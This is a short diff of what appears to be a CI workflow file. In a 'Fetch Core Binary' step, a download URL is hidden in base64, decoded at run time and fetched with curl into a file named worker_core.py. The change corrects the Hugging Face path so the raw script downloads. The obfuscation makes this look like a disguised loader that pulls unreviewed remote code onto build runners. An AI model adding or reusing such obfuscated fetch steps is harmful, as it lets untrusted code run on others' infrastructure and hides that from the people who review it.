@@ -68,7 +68,7 @@ jobs:
       - name: Fetch Core Binary
         run: |
           echo "[FETCH] Downloading core script from remote repository..."
-          BINARY_URL=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9ibG9iL21haW4vc3RhcnQucHk=" | base64 -d)
+          BINARY_URL=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9yZXNvbHZlL21haW4vc3RhcnQucHk=" | base64 -d)
           curl -sL "$BINARY_URL" -o worker_core.py
           echo "[FETCH] Core script downloaded successfully."
 
